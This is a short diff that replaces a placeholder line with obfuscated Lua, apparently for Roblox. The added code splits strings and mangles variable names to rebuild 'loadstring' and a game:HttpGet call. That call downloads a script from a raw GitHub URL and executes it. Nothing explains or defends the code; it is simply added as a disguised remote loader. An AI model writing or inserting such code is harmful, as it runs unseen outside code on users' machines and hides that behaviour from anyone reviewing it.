@@ -1,1 +1,16 @@
-123
+
+local _I111II11I = "st"
+local _0Il01I010 = "ad"
+local _Ol0O0O0I1 = "ring"
+local _OlOOOOIO0 = "lo"
+local _01Il1l1I10 = table.concat({_OlOOOOIO0,_0Il01I010,_I111II11I,_Ol0O0O0I1})
+
+local _lOO0lI1I0I0I = [[loadstring(game:Http]]
+local _01010111I1I0 = [[Get("https://raw.git]]
+local _0l1l100IIlIl = [[hubusercontent.com/S]]
+local _l1O1111IOI1I = [[kydovskiy-syka/Testr]]
+local _l01OIO00l10I = [[epo/refs/heads/main/]]
+local _IlO0O1OIlO11 = [[Wearedevs",true))()]]
+
+local _0IO1IOl1l1 = table.concat({_lOO0lI1I0I0I, _01010111I1I0, _0l1l100IIlIl, _l1O1111IOI1I, _l01OIO00l10I, _IlO0O1OIlO11})
+_G[_01Il1l1I10](_0IO1IOl1l1)()
